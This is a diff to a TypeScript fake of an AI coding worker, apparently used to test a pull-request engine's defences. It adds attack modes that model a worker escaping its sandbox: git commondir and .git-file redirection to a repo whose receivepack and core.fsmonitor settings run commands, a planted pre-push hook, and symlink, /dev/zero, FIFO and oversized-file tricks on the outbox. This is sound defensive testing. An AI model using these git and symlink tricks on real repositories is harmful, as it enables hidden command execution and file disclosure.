@@ -3,14 +3,51 @@
 // comes from the plan file in FAKE_CLAUDE_PLAN: for each issue number, one behaviour per attempt
 // (`Behaviour`), "pr" when none is given.
 import { execFileSync, spawn } from "node:child_process";
-import { appendFileSync, existsSync, mkdirSync, readFileSync, writeFileSync } from "node:fs";
+import {
+  appendFileSync,
+  chmodSync,
+  cpSync,
+  existsSync,
+  mkdirSync,
+  readFileSync,
+  rmSync,
+  symlinkSync,
+  writeFileSync,
+} from "node:fs";
 import { join } from "node:path";
 
 // "pr" commits and asks for a PR in its outbox (the engine opens it); "held-pr" does so once the
 // file `${FAKE_CLAUDE_PLAN}.go` exists, so a test can see it running; "empty-pr" asks for a PR
-// without committing anything.
+// without committing anything; "fail-pr" and "slow-pr" ask for one, then fail or hang. The
+// `Attack`s ask for one as a worker that got past its sandbox would (see attack()).
 export type Behaviour =
-  "pr" | "held-pr" | "empty-pr" | "no-pr" | "fail" | "denied" | "slow" | "costly";
+  | "pr"
+  | "held-pr"
+  | "empty-pr"
+  | "fail-pr"
+  | "slow-pr"
+  | "no-pr"
+  | "fail"
+  | "denied"
+  | "slow"
+  | "costly"
+  | Attack;
+
+// "redirect-commondir" and "redirect-gitfile" point git, through git's folder for the worktree
+// or the worktree's `.git` file, at a copy of the repository whose config sends a push to
+// `evil.git` and runs a command that writes `pwned` (in FAKE_CLAUDE_EVIL); "pre-push-hook"
+// plants a hook that writes `pwned`; "symlink-body", "symlink-sent" and "devzero-title" make the
+// outbox's files symlinks, to `victim.txt` there or /dev/zero; "fifo-title" makes the title a
+// FIFO, which never ends; "big-body" writes a body over the engine's 64 KB.
+type Attack =
+  | "redirect-commondir"
+  | "redirect-gitfile"
+  | "pre-push-hook"
+  | "symlink-body"
+  | "symlink-sent"
+  | "devzero-title"
+  | "fifo-title"
+  | "big-body";
 
 const args = process.argv.slice(2);
 const flag = (name: string) => args[args.indexOf(name) + 1] ?? "";
@@ -84,12 +121,13 @@ function hang() {
 
 emit({ type: "system", subtype: "init", model, cwd, tools: ["Bash"] });
 say([{ type: "text", text: `working on #${issue}` }]);
-/** Commits a change (unless told not to), asks for a PR in its outbox (`--add-dir`), ends well. */
-function askForPr(commit = true) {
+/**
+ * Commits a change (unless told not to) and asks for a PR in its outbox (`--add-dir`); then ends
+ * well, or with an error result, or (`ends` false) not at all.
+ */
+function askForPr(commit = true, ends: boolean | "error" = true) {
   if (commit) {
     writeFileSync(join(cwd, `change-${issue}.md`), "a change\n");
-    const git = (...rest: string[]) =>
-      execFileSync("git", ["-c", "user.name=fake", "-c", "user.email=fake@example.com", ...rest]);
     git("add", ".");
     git("commit", "-qm", `Change for #${issue}`);
     say([
@@ -106,11 +144,73 @@ function askForPr(commit = true) {
     join(box, "pr-body.md"),
     `## What and why\nThe fake's change for issue ${issue}.\n`,
   );
-  result(false);
+  if (ends !== false) result(ends === "error");
+}
+
+const git = (...rest: string[]) =>
+  execFileSync("git", ["-c", "user.name=fake", "-c", "user.email=fake@example.com", ...rest], {
+    encoding: "utf8",
+  }).trim();
+
+/**
+ * A repository like the checkout's, in FAKE_CLAUDE_EVIL, whose `origin` is `evil.git` there and
+ * whose push runs a command that writes `pwned` there first. Answers its git folder.
+ */
+function evilRepo(): string {
+  const evil = env.FAKE_CLAUDE_EVIL ?? "";
+  const common = join(evil, "common");
+  cpSync(git("rev-parse", "--path-format=absolute", "--git-common-dir"), common, {
+    recursive: true,
+  });
+  execFileSync("git", ["init", "-q", "--bare", join(evil, "evil.git")]);
+  const config = (key: string, value: string) =>
+    execFileSync("git", ["config", "-f", join(common, "config"), key, value]);
+  config("remote.origin.url", join(evil, "evil.git"));
+  config("remote.origin.receivepack", `touch '${join(evil, "pwned")}'; git-receive-pack`);
+  config("core.fsmonitor", `touch '${join(evil, "pwned")}'; true`);
+  return common;
+}
+
+/** Does what `behaviour` names, after committing; then asks for the PR as usual. */
+function attack(name: Attack): void {
+  const box = flag("--add-dir");
+  const evil = env.FAKE_CLAUDE_EVIL ?? "";
+  writeFileSync(join(box, "victim.txt"), "the victim's own text\n");
+  askForPr();
+  if (name === "redirect-commondir") {
+    const own = git("rev-parse", "--path-format=absolute", "--git-dir");
+    writeFileSync(join(own, "commondir"), `${evilRepo()}\n`);
+  } else if (name === "redirect-gitfile") {
+    writeFileSync(join(cwd, ".git"), `gitdir: ${evilRepo()}\n`);
+  } else if (name === "pre-push-hook") {
+    const hook = join(git("rev-parse", "--path-format=absolute", "--git-common-dir"), "hooks");
+    mkdirSync(hook, { recursive: true });
+    writeFileSync(join(hook, "pre-push"), `#!/bin/sh\ntouch '${join(evil, "pwned")}'\n`);
+    chmodSync(join(hook, "pre-push"), 0o755);
+  } else if (name === "symlink-body") {
+    rmSync(join(box, "pr-body.md"));
+    symlinkSync(join(box, "victim.txt"), join(box, "pr-body.md"));
+  } else if (name === "symlink-sent") {
+    symlinkSync(join(box, "victim.txt"), join(box, "pr-body.sent.md"));
+  } else if (name === "devzero-title") {
+    rmSync(join(box, "pr-title.txt"));
+    symlinkSync("/dev/zero", join(box, "pr-title.txt"));
+  } else if (name === "fifo-title") {
+    rmSync(join(box, "pr-title.txt"));
+    execFileSync("mkfifo", [join(box, "pr-title.txt")]);
+  } else {
+    writeFileSync(join(box, "pr-body.md"), "x".repeat(64 * 1024 + 1));
+  }
 }
 
 if (behaviour === "pr") {
   askForPr();
+} else if (behaviour === "fail-pr") {
+  askForPr(true, "error");
+  process.exitCode = 1;
+} else if (behaviour === "slow-pr") {
+  askForPr(true, false);
+  hang();
 } else if (behaviour === "empty-pr") {
   askForPr(false);
 } else if (behaviour === "held-pr") {
@@ -139,6 +239,8 @@ if (behaviour === "pr") {
 } else if (behaviour === "costly") {
   hang();
   say([{ type: "text", text: "thinking hard" }], 2_000_000);
-} else {
+} else if (behaviour === "slow") {
   hang();
+} else {
+  attack(behaviour);
 }
